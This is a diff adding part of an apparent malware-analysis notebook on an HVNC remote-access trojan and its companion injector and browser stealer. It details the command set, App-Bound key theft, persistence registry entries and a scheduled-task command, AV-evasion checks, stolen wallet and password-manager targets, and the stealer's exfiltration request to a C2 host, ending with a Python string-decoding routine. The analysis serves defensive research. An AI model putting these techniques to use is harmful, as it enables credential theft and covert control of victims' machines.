+<p>It removes <code>app_bound_encrypted_key</code> and <code>aster_app_bound_encrypted_key</code>.</p>
+</li>
+<li>
+<p>It patches every <code>v20</code> record prefix to <code>v10</code> in the clone's <code>Cookies</code>, <code>Login Data</code> and <code>Web Data</code>.</p>
+</li>
+</ol>
+<p>The hidden browser then decrypts the victim's cookies and passwords with a key the operator already holds. The HVNC itself has no cookie or password decryption code.</p>
+<p>Other browser features:</p>
+<ul>
+<li>
+<p><strong>Cookie injection.</strong> <code>cookies:load</code> replays operator-supplied cookies into the hidden browser with <code>Network.setCookie</code>.</p>
+</li>
+<li>
+<p><strong>Site and credential theft.</strong> <code>sites_dump</code> copies <code>Top Sites</code>, <code>History</code> and <code>Login Data</code> into an in-memory <code>sites.zip</code> and sends it over the file channel. Files locked by the running browser are read by duplicating the browser's own file handles.</p>
+</li>
+<li>
+<p><strong>Supported browsers.</strong> Chrome, Edge, Brave, Vivaldi, Yandex, Opera, Opera GX and Firefox.</p>
+</li>
+</ul>
+<h4 id="File-Manager,-Shell-and-Process-Control">
+<a class="anchor" href="#File-Manager,-Shell-and-Process-Control" aria-hidden="true"><span class="octicon octicon-link"></span></a>File Manager, Shell and Process Control<a class="anchor-link" href="#File-Manager,-Shell-and-Process-Control"> </a>
+</h4>
+<ul>
+<li>
+<p><strong>File manager</strong> (<code>fs:*</code> commands on the file channel). It lists, creates, deletes, uploads and downloads files. Downloads go out in 1 MiB chunks. In version 2 and later, folders and multi-file selections are zipped in memory (stored, up to 2 GB).</p>
+</li>
+<li>
+<p><strong>Remote shell</strong> (<code>shell</code>, <code>cmd:exec</code>). It runs one command per call in a new <code>cmd.exe /Q /D</code> process, or in PowerShell when the type is <code>ps</code> or <code>powershell</code>. stdin and stdout use the named pipes <code>\Device\NamedPipe\S.&lt;n&gt;</code> and <code>A.&lt;n&gt;</code>. Output lines are sent back as <code>log,shell:&lt;type&gt;:stdout,&lt;line&gt;</code> with the line Base64-encoded. The process is killed after 300 seconds.</p>
+</li>
+<li>
+<p><strong>Process kill.</strong> <code>process:kill</code> ends every process with a given image name.</p>
+</li>
+</ul>
+<h4 id="Modules-and-Injection">
+<a class="anchor" href="#Modules-and-Injection" aria-hidden="true"><span class="octicon octicon-link"></span></a>Modules and Injection<a class="anchor-link" href="#Modules-and-Injection"> </a>
+</h4>
+<p>Modules arrive over the file channel with <code>module:begin</code>, <code>module:chunk</code> and <code>module:end</code>. <code>module:begin</code> carries three flags (do not run, persist, launch mode), a persistence method and name, a delay and optional arguments.</p>
+<ul>
+<li>
+<p><strong><code>.heiz</code> modules</strong> stay in memory. The format is a 16-byte header (magic <code>HEIZ</code>, entry RVA, argument RVA, size) followed by a PE32+ image.</p>
+<ul>
+<li>In version 2 and later the host is <code>smartscreen.exe</code> or <code>ctfmon.exe</code>. The HVNC falls back to a browser executable when Bitdefender's <code>atcuf64.dll</code> is loaded in its own process or neither program exists. Version 1 always uses the first installed browser.</li>
+<li>The host is created with <code>ZwCreateUserProcess</code> with <code>explorer.exe</code> as the spoofed parent, and the module is manually mapped into it without import processing.</li>
+<li>It is started by an APC, or, when Sophos HitmanPro.Alert (<code>hmpalert.dll</code>) is loaded, by hijacking the suspended thread's context.</li>
+</ul>
+</li>
+<li>
+<p><strong>Other modules</strong> are written to <code>%TEMP%\modules\&lt;name&gt;</code>. The persistence method is applied if requested, then the module is started with <code>CreateProcessW</code> (hidden window) or with <code>ZwCreateUserProcess</code> under a spoofed <code>explorer.exe</code> parent.</p>
+</li>
+<li>
+<p><strong>ZIP modules</strong> get their own path in version 3; see <a href="#Versions">Versions</a>.</p>
+</li>
+</ul>
+<h4 id="Persistence">
+<a class="anchor" href="#Persistence" aria-hidden="true"><span class="octicon octicon-link"></span></a>Persistence<a class="anchor-link" href="#Persistence"> </a>
+</h4>
+<p>Persistence is applied only to a module dropped by <code>module:end</code>, never to the HVNC itself. There is no standalone install command.</p>
+<table>
+<thead>
+<tr>
+<th>Method</th>
+<th>What is written</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>
+<code>run</code> (default, and any unrecognised method)</td>
+<td>
+<code>HKCU\Software\Microsoft\Windows\CurrentVersion\Run</code>, value = the persistence name (default: the module name) = <code>"&lt;path&gt;"</code> (quoted)</td>
+</tr>
+<tr>
+<td><code>logonscript</code></td>
+<td>
+<code>HKCU\Environment\UserInitMprLogonScript</code> = <code>&lt;path&gt;</code>
+</td>
+</tr>
+<tr>
+<td><code>load</code></td>
+<td>
+<code>HKCU\Software\Microsoft\Windows NT\CurrentVersion\Windows\Load</code> = <code>&lt;path&gt;</code>
+</td>
+</tr>
+<tr>
+<td><code>com</code></td>
+<td>
+<code>HKCU\Software\Classes\CLSID\{01575CFE-9A55-4003-A5E1-F38D1EBDCBE1}\InprocServer32</code> (Default) = <code>&lt;path&gt;</code> (the uploaded module, expected to be a DLL); <code>ThreadingModel</code> = <code>Both</code>
+</td>
+</tr>
+<tr>
+<td><code>task</code></td>
+<td>PowerShell <code>Register-ScheduledTask -TaskName '&lt;persistence name&gt;'</code> with <code>New-ScheduledTaskAction -Execute '&lt;path&gt;'</code>, <code>-AtLogon -User $env:USERNAME</code>, <code>-AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -MultipleInstances IgnoreNew</code>, <code>-Force</code>. Started after the delay</td>
+</tr>
+</tbody>
+</table>
+<p><code>persist:remove</code> removes one method per call. A <code>task</code> entry is removed by running <code>Unregister-ScheduledTask</code> in PowerShell.</p>
+<h4 id="Commands">
+<a class="anchor" href="#Commands" aria-hidden="true"><span class="octicon octicon-link"></span></a>Commands<a class="anchor-link" href="#Commands"> </a>
+</h4>
+<p>There are 54 inbound commands. All 52 commands of versions 1 and 2 exist in every later build; <code>clipboard</code> and <code>paste</code> arrive in late version 2. Two command names were not recovered, so the table gives their hashes. The Channel column means:</p>
+<ul>
+<li>
+<p><strong>agent</strong>: control channel</p>
+</li>
+<li>
+<p><strong>input</strong>: forwarded to the hidden desktop, VNC or browser</p>
+</li>
+<li>
+<p><strong>CDP</strong>: browser commands sent over the DevTools Protocol</p>
+</li>
+<li>
+<p><strong>worker</strong>: the browser worker thread</p>
+</li>
+<li>
+<p><strong>file</strong>: file channel</p>
+</li>
+</ul>
+<table>
+<thead>
+<tr>
+<th>Command</th>
+<th>Channel</th>
+<th>What it does</th>
+<th>v1</th>
+<th>v2</th>
+<th>late v2</th>
+<th>v3</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>shell</code></td>
+<td>agent</td>
+<td>Runs one command in a new <code>cmd.exe</code> (or PowerShell for type <code>ps</code>/<code>powershell</code>) with pipe I/O. Output lines go back as <code>log,shell:&lt;type&gt;:stdout|stderr,&lt;b64 line&gt;</code>, then <code>log,shell,&lt;exit code&gt;</code>
+</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>cmd:exec</code></td>
+<td>agent</td>
+<td>Same as <code>shell</code>, but with a request id: duplicate detection, <code>cmd:ack,&lt;id&gt;</code> and a final <code>cmd:result,&lt;id&gt;,ok|error</code>
+</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td>
+<code>0x1A9938BE</code> (name unknown)</td>
+<td>agent</td>
+<td>Sends the host identity (<code>identity,&lt;b64 JSON&gt;</code>: MachineGuid, user, build, PC, domain, arch, CPUs, Windows version) and the browser/profile list (<code>profiles,</code>)</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>fs:channel</code></td>
+<td>agent</td>
+<td>
+<code>open</code>/<code>on</code>: tells the <code>file_agent</code> channel to connect (<code>fs:ack,open</code>). <code>close</code>/<code>off</code>: closes it</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>settings</code></td>
+<td>agent</td>
+<td>Starts a browser session. Arguments: browser (default <code>chrome</code>), mode <code>hvnc</code> (cloned profile) or <code>hvnc_original</code> (kills the user's browser and uses the real profile), profile, window size and flags. Kills any running session browser first</td>
+<td>✓¹</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>hvnc:start</code></td>
+<td>agent</td>
+<td>Creates hidden desktop <code>D&lt;n&gt;</code> and runs an operator-supplied command line on it (<code>CreateProcessW</code> with <code>lpDesktop</code>); starts frame streaming</td>
+<td>✓¹</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>hvnc:stop</code></td>
+<td>agent</td>
+<td>Stops capture, closes every window on the hidden desktop, kills the launched processes, closes the desktop</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>vnc:start</code></td>
+<td>agent</td>
+<td>Mirrors the visible desktop (optional output size)</td>
+<td>✓¹</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>vnc:stop</code></td>
+<td>agent</td>
+<td>Stops visible-desktop mirroring</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>resolution</code></td>
+<td>agent</td>
+<td>Sets the streamed frame size (hVNC or VNC)</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>screen:capture</code></td>
+<td>agent</td>
+<td>One JPEG screenshot (quality 65) of the visible desktop, sent like a file download</td>
+<td>✓¹</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>sites_dump</code></td>
+<td>agent</td>
+<td>Copies <code>Top Sites</code>, <code>History</code> and <code>Login Data</code> of a browser (field 2 = browser key, default <code>chrome</code>) into an in-memory <code>sites.zip</code> and sends it over the file channel; locked files are read by handle duplication</td>
+<td>✓¹</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>close_engine</code></td>
+<td>agent</td>
+<td>Kills the session browser and tears down the current mode</td>
+<td>✓¹</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>close</code></td>
+<td>agent</td>
+<td>As <code>close_engine</code>, and also closes the browser over CDP; optional exe name, all of whose processes are killed</td>
+<td>✓¹</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td>
+<code>0x05CC45D5</code> (best match <code>close_all</code>)</td>
+<td>agent</td>
+<td>Same handler as <code>close</code> (identical behaviour)</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>session:kill</code></td>
+<td>agent</td>
+<td>Tears everything down and <strong>terminates the bot process</strong>
+</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td>
+<code>click</code> / <code>right_click</code>
+</td>
+<td>input</td>
+<td>Left/right click at x,y (hVNC: window messages with hit-testing; VNC: <code>SendInput</code>; headless: CDP mouse events)</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>dblclick</code></td>
+<td>input</td>
+<td>Double-click at x,y; hVNC and VNC only (no CDP double-click exists)</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>hover</code></td>
+<td>input</td>
+<td>Mouse move to x,y</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td>
+<code>mouse_down</code> / <code>mouse_up</code>
+</td>
+<td>input</td>
+<td>Press/release the left or right button at x,y (drag)</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>scroll</code></td>
+<td>input</td>
+<td>Mouse wheel at x,y (default 400,400); in CDP without x,y it runs <code>window.scrollBy</code>
+</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>type</code></td>
+<td>input</td>
+<td>Types raw text (<code>WM_CHAR</code> per character in hVNC, <code>SendInput</code> Unicode in VNC, <code>Input.insertText</code> in CDP)</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>enter</code></td>
+<td>input</td>
+<td>Presses Enter</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>clear</code></td>
+<td>input</td>
+<td>Clears the focused field (200 × Backspace, or JavaScript in CDP)</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>navigate</code></td>
+<td>CDP</td>
+<td>Opens a URL in the current tab (adds <code>https://</code> if missing)</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td>
+<code>0x43E23CCB</code> (name unknown)</td>
+<td>CDP</td>
+<td>Opens a new tab (<code>/json/new</code>) and navigates it to the URL as given</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td>
+<code>back</code> / <code>forward</code> / <code>refresh</code>
+</td>
+<td>CDP</td>
+<td>
+<code>history.back()</code>, <code>history.forward()</code> or <code>location.reload()</code> in the page</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>tabs</code></td>
+<td>worker</td>
+<td>Lists tabs: hidden-desktop windows (hVNC) or CDP page targets, as <code>tabs,&lt;b64 JSON&gt;</code>
+</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>sites</code></td>
+<td>worker</td>
+<td>Sends an empty <code>sites,</code>, then the tab list</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>close_tab_handle</code></td>
+<td>worker</td>
+<td>Closes a tab (<code>WM_CLOSE</code> to the window in hVNC, <code>/json/close/&lt;id&gt;</code> in CDP)</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>switch_tab_handle</code></td>
+<td>worker</td>
+<td>Makes a tab or window the active target</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>user_agent</code></td>
+<td>CDP</td>
+<td>Overrides the browser's User-Agent (<code>Emulation.setUserAgentOverride</code>)</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>cookies:load</code></td>
+<td>CDP</td>
+<td>Injects operator-supplied cookies into the hidden browser (<code>Network.setCookie</code>), i.e. session hijacking</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>clipboard</code></td>
+<td>agent</td>
+<td>Reads the clipboard text (Unicode, up to 8 KB) and sends it. While a session runs, clipboard changes are also pushed <strong>automatically</strong>
+</td>
+<td>–</td>
+<td>–</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>paste</code></td>
+<td>agent</td>
+<td>Types Base64-supplied text (up to 4 KB) into the target: <code>WM_CHAR</code> in hVNC (200-character chunks), or a click then <code>SendInput</code> Unicode in VNC</td>
+<td>–</td>
+<td>–</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>fs:list</code></td>
+<td>file</td>
+<td>Lists a directory (or drives when the path is empty) as <code>fs:list,&lt;id&gt;,&lt;b64 JSON&gt;</code>
+</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>fs:mkdir</code></td>
+<td>file</td>
+<td>Creates a directory</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>fs:delete</code></td>
+<td>file</td>
+<td>Deletes a file, or a directory recursively</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>fs:download</code></td>
+<td>file</td>
+<td>Downloads a file in 1 MiB chunks; a folder or a multi-file selection is zipped (stored, ≤2 GB)</td>
+<td>✓¹</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>fs:download_range</code></td>
+<td>file</td>
+<td>Downloads part of a file (offset, length)</td>
+<td>✓¹</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td>
+<code>fs:upload_begin</code> / <code>_chunk</code> / <code>_end</code> / <code>_cancel</code>
+</td>
+<td>file</td>
+<td>Uploads a file in Base64 chunks; cancel deletes the partial file</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td>
+<code>module:begin</code> / <code>module:chunk</code>
+</td>
+<td>file</td>
+<td>Starts and receives a module upload. <code>.heiz</code> is kept in memory; other names are written to <code>%TEMP%\modules\&lt;name&gt;</code>
+</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓²</td>
+</tr>
+<tr>
+<td><code>module:end</code></td>
+<td>file</td>
+<td>Finishes a module. <code>.heiz</code>: manual-mapped into a spawned host process. Other: optional persistence (run, logonscript, load, com, task), then run it</td>
+<td>✓¹</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓²</td>
+</tr>
+<tr>
+<td><code>module:cancel</code></td>
+<td>file</td>
+<td>Aborts a module upload</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>process:kill</code></td>
+<td>file</td>
+<td>Kills every process with a given image name</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+<tr>
+<td><code>persist:remove</code></td>
+<td>file</td>
+<td>Removes one persistence entry (run, logonscript, load, com, or task via <code>Unregister-ScheduledTask</code>)</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+<td>✓</td>
+</tr>
+</tbody>
+</table>
+<p>¹ Present in version 1 with a difference; see <a href="#Versions">Versions</a>.</p>
+<p>² Changed in version 3; see <a href="#Versions">Versions</a>.</p>
+<h3 id="Injector">
+<a class="anchor" href="#Injector" aria-hidden="true"><span class="octicon octicon-link"></span></a>Injector<a class="anchor-link" href="#Injector"> </a>
+</h3>
+<p>The injector is a small x64 EXE with no imports and a fake version resource ("HardSoft Inc. / Host Network Service / hostdiag.exe"). It carries the stealer DLL encrypted with the same kind of ChaCha-style cipher, using a per-build key and nonce. It uses the HVNC's syscall machinery: an ordered subset of 40 of the HVNC's 52 indirect syscalls, the random gadgets and the spoofed call stack.</p>
+<p>It runs in this order:</p>
+<ol>
+<li>
+<p>Finds installed browsers (Chrome, Edge, Brave, Chromium, Firefox, Vivaldi, Yandex, Opera, Opera GX) under <code>%LOCALAPPDATA%</code>, <code>%PROGRAMFILES%</code> and <code>%PROGRAMFILES(X86)%</code>.</p>
+</li>
+<li>
+<p>Starts each one with <code>ZwCreateUserProcess</code>, with <code>explorer.exe</code> as the spoofed parent and the browser's newest version folder as the DLL search path.</p>
+</li>
+<li>
+<p>Decrypts the stealer, removes its export directory and maps it into the new browser process.</p>
+</li>
+<li>
+<p>Starts the stealer's <code>Bootstrap</code> export with an early-bird APC on the browser's first thread. In the newest build, if HitmanPro.Alert is loaded, it creates the thread suspended and hijacks its context instead.</p>
+</li>
+<li>
+<p>Runs a final pass in the first installed browser with a flag that tells the stealer to collect machine-wide data, then exits.</p>
+</li>
+</ol>
+<h3 id="Stealer">
+<a class="anchor" href="#Stealer" aria-hidden="true"><span class="octicon octicon-link"></span></a>Stealer<a class="anchor-link" href="#Stealer"> </a>
+</h3>
+<p>The stealer is a DLL whose export directory names it <code>chrome_decrypt.dll</code>, with one export, <code>Bootstrap</code>. <code>Bootstrap</code> is a reflective loader. It finishes loading the DLL and calls <code>DllMain</code> with the injector's flag. The stealer uses the same syscall machinery and ETW bypass as the loader.</p>
+<p><strong>Keys.</strong> Inside the browser, the stealer asks the browser's own elevation service for the App-Bound key. It calls <code>CoCreateInstance</code> on the browser's elevation CLSID, sets impersonation and dynamic cloaking with <code>CoSetProxyBlanket</code>, and calls <code>DecryptData</code>. This works only from inside the genuine browser process, which is why the injector exists. The legacy key comes from DPAPI (<code>CryptUnprotectData</code>). The CLSID and IID table covers Chrome, Chrome Beta, Brave and Edge, including the <code>IElevator2</code> interface, and matches the ChromElevator project.</p>
+<p><strong>Per browser</strong> it collects, for every profile:</p>
+<ul>
+<li>
+<p><code>Local State</code>, <code>Cookies</code>, <code>Login Data</code>, <code>Login Data For Account</code>, <code>Web Data</code>, Yandex <code>Ya Passman Data</code>, <code>payments_passman</code> and extension storage;</p>
+</li>
+<li>
+<p>a <code>master_key.txt</code> with the decrypted keys.</p>
+</li>
+</ul>
+<p>The databases are sent raw, together with the keys. For Firefox it loads the browser's own <code>nss3.dll</code>, decrypts saved logins into <code>logins_decrypted.json</code>, and takes <code>cookies.sqlite</code>, <code>key4.db</code> and extension data.</p>
+<p><strong>Once per machine</strong> it collects:</p>
+<ul>
+<li>
+<p>a <code>system_info.txt</code> with host details and the build tag;</p>
+</li>
+<li>
+<p>Telegram Desktop <code>tdata</code>;</p>
+</li>
+<li>
+<p>38 wallet, password manager and authenticator targets: 1Password, Armory, Atomic, Authy, BitPay, Bitcoin Core, Bitwarden, Bytecoin, Cake Wallet, Coin Wallet, Coinomi, Dash Core, Dogecoin Core, Electron Cash, Electrum (BTC, BCH, BTG, LTC, SV), Ethereum keystore, Exodus, Frame, Guarda, Komodo, Ledger Live, Litecoin Core, Monero, MyCrypto, NOW Wallet, OWNR Wallet, OneKey, Railway, Sparrow, Specter, TonKeeper, Wasabi, WinAuth and Yubico Authenticator.</p>
+</li>
+</ul>
+<p><strong>Upload.</strong> Everything is packed into a stored ZIP, prefixed with a 4-byte seed and XORed with a keystream from a small PRNG. It is sent in pieces of up to 2 MiB:</p>
+
+<pre><code>POST https://&lt;C2&gt;:8443/api/v2/report/diagnostic?c=&lt;MachineGuid&gt;&amp;id=&lt;16 hex&gt;&amp;o=&lt;offset&gt;&amp;t=&lt;total&gt;
+Content-Type: application/octet-stream
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/144.0.0.0 Safari/537.36</code></pre>
+<p>The C2 hosts are the same domains the HVNC builds use, and the stealer's build tags (<code>001</code>, <code>002</code>) are HVNC build tags. When it finishes, the stealer terminates the browser. We also saw this exact request in a sandbox run of an HVNC sample. There, the <code>c</code> value had an extra <code>_&lt;address&gt;</code> suffix that our stealer builds do not add, so that traffic came from a later stealer build.</p>
+<h3 id="Versions">
+<a class="anchor" href="#Versions" aria-hidden="true"><span class="octicon octicon-link"></span></a>Versions<a class="anchor-link" href="#Versions"> </a>
+</h3>
+<p>We group HVNC builds into versions by code features. File size is no guide: some later builds are much larger only because an obfuscation pass turns simple arithmetic into long mixed boolean-arithmetic expressions.</p>
+<table>
+<thead>
+<tr>
+<th></th>
+<th>Version 1</th>
+<th>Version 2</th>
+<th>Late version 2</th>
+<th>Version 3</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Builds</td>
+<td>6</td>
+<td>19</td>
+<td>2</td>
+<td>11</td>
+</tr>
+<tr>
+<td>First seen</td>
+<td>July 2026</td>
+<td>Aug to Nov 2026</td>
+<td>–</td>
+<td>Oct to Nov 2026</td>
+</tr>
+<tr>
+<td>Build tags</td>
+<td>
+<code>b2</code>, <code>002</code>, <code>003</code>, <code>001</code>, <code>004</code>, <code>g3</code>
+</td>
+<td>
+<code>001</code>, <code>002</code>, <code>111</code>, <code>070</code>, <code>auto</code>
+</td>
+<td>
+<code>001</code>, <code>002</code>
+</td>
+<td>
+<code>001</code>, <code>111</code>, <code>002</code>, <code>cf</code>
+</td>
+</tr>
+<tr>
+<td>Commands</td>
+<td>52</td>
+<td>52</td>
+<td>54</td>
+<td>54</td>
+</tr>
+<tr>
+<td>String cipher</td>
+<td>ChaCha20 structure, non-standard rotations</td>
+<td>standard ChaCha20 rotations</td>
+<td>as version 2</td>
+<td>as version 2</td>
+</tr>
+<tr>
+<td>Network stack</td>
+<td>fixed WebSocket key, no Accept check, proxy support</td>
+<td>as version 1</td>
+<td>rewritten</td>
+<td>as late version 2</td>
+</tr>
+<tr>
+<td>ZIP modules</td>
+<td>written to disk and run</td>
+<td>as version 1</td>
+<td>as version 1</td>
+<td>unpacked and run with <code>pythonw.exe</code>
+</td>
+</tr>
+</tbody>
+</table>
+<p><strong>Version 1 to version 2</strong></p>
+<ul>
+<li>
+<p>Browser commands move to a job queue on a worker thread. In version 1 every DevTools call and teardown blocks the control channel.</p>
+</li>
+<li>
+<p><code>fs:download</code> gains multi-file selections and error reasons. Version 1 zips a single folder but cannot download a selection.</p>
+</li>
+<li>
+<p><code>.heiz</code> injection gains the <code>smartscreen.exe</code> / <code>ctfmon.exe</code> host, the Bitdefender and HitmanPro.Alert checks and the thread-hijack path. Version 1 always injects into the first installed browser by APC.</p>
+</li>
+<li>
+<p>VNC capture gains a <code>StretchBlt</code> capture path (10 win32u syscalls in version 1, 13 in version 2).</p>
+</li>
+<li>
+<p>The browser launch adds <code>--disable-gpu</code> and <code>--remote-allow-origins=*</code>.</p>
+</li>
+</ul>
+<p><strong>Late version 2: clipboard theft and a new network stack</strong></p>
+<ul>
+<li>
+<p><strong>Clipboard theft.</strong> <code>clipboard</code> reads the clipboard text (Unicode, up to 8 KB) and sends it. Once a session has started, the agent loop and the hidden-desktop loop also check the clipboard sequence number and send every new clipboard text without a command.</p>
+</li>
+<li>
+<p><strong>Paste.</strong> <code>paste</code> types Base64-supplied text of up to 4 KB into the target window. On the hidden desktop it posts a <code>WM_CHAR</code> message per character in chunks of 200; in VNC mode it clicks at the last cursor position and types with <code>SendInput</code>.</p>
+</li>
+<li>
+<p><strong>Network rewrite.</strong></p>
+<ul>
+<li>The WebSocket key is now random per connection, and the <code>Sec-WebSocket-Accept</code> value (SHA-1 of the key and the WebSocket GUID) and the HTTP 101 status are checked.</li>
+<li>When DoH fails, names are resolved by plain DNS over UDP 53 to the DNS servers listed in the registry.</li>
+<li>Proxy support is gone.</li>
+<li>The TLS ClientHello is unchanged, so the JA3 still matches.</li>
+</ul>
+</li>
+</ul>
+<p><strong>Version 3: Python modules</strong></p>
+<p>A <code>.zip</code> module is now kept in memory like a <code>.heiz</code> module. On <code>module:end</code>:</p>
+<ol>
+<li>
+<p>The HVNC parses the ZIP itself (stored entries only, as there is no decompression code) and writes every entry to the module folder.</p>
+</li>
+<li>
+<p>It looks for an entry named <code>pythonw.exe</code> and for the first entry whose name ends in <code>.html</code>.</p>
+</li>
+<li>
+<p>If it finds both, it starts <code>"&lt;dir&gt;\pythonw.exe" "&lt;dir&gt;\&lt;name&gt;.html"</code>, either with <code>CreateProcessW</code> and a hidden window or with <code>ZwCreateUserProcess</code> under a spoofed <code>explorer.exe</code> parent.</p>
+</li>
+</ol>
+<p>This lets the operator push a bundled Python runtime with a script and run it without a console window. The <code>task</code> persistence method gains an <code>-Argument</code> parameter to match.</p>
+
+</div>
+</div>
+</div>
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<h3 id="Decoding-the-Strings">
+<a class="anchor" href="#Decoding-the-Strings" aria-hidden="true"><span class="octicon octicon-link"></span></a>Decoding the Strings<a class="anchor-link" href="#Decoding-the-Strings"> </a>
+</h3>
+<p>The HVNC's strings use ChaCha20 with a 48-byte block of custom constants and key, a 12-byte nonce and a separate block counter for every string. All three change from build to build. The C2 table is a list of <code>{pointer, length, counter}</code> descriptors in <code>.rdata</code>. The function below decrypts one string; we run it on the C2 table of build <code>070</code> (<a href="https://www.unpac.me/results/5e01096b-7a21-4077-838e-394681a92c4e?hash=92df17cb94b77374408e52e2f1ed3b994f04e42bb2b2d8f2b9d235e4b4ae537c#/">92df17cb94b77374408e52e2f1ed3b994f04e42bb2b2d8f2b9d235e4b4ae537c</a>), whose 48-byte block is at RVA <code>0x9C3C0</code>.</p>
+
+</div>
+</div>
+</div>
+    
+    
+<div class="cell border-box-sizing code_cell rendered">
+<div class="input">
+
+<div class="inner_cell">
+    <div class="input_area">
+<div class=" highlight hl-python"><pre><span></span><span class="kn">import</span> <span class="nn">struct</span>
+<span class="kn">import</span> <span class="nn">pefile</span>
+
+
+<span class="k">def</span> <span class="nf">rotl</span><span class="p">(</span><span class="n">v</span><span class="p">,</span> <span class="n">n</span><span class="p">):</span>
+    <span class="k">return</span> <span class="p">((</span><span class="n">v</span> <span class="o">&lt;&lt;</span> <span class="n">n</span><span class="p">)</span> <span class="o">|</span> <span class="p">(</span><span class="n">v</span> <span class="o">&gt;&gt;</span> <span class="p">(</span><span class="mi">32</span> <span class="o">-</span> <span class="n">n</span><span class="p">)))</span> <span class="o">&amp;</span> <span class="mh">0xffffffff</span>
+
+
+<span class="k">def</span> <span class="nf">quarter</span><span class="p">(</span><span class="n">s</span><span class="p">,</span> <span class="n">a</span><span class="p">,</span> <span class="n">b</span><span class="p">,</span> <span class="n">c</span><span class="p">,</span> <span class="n">d</span><span class="p">):</span>
